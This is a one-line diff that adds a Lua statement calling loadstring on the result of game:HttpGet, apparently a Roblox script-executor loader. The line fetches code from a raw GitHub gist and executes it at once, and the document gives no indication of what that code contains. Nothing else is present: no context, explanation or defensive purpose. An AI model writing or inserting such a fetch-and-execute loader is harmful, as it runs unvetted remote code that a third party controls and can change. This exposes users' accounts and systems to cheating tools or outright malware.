@@ -1,0 +1,1 @@
+loadstring(game:HttpGet("https://gist.githubusercontent.com/tareqmahmudtax-ship-it/80e350be4c0ab7a02f2d178142fe37ba/raw/fffcce3e50f8b93e41acaf20941847ebea15b031/gistfile1.txt"))()
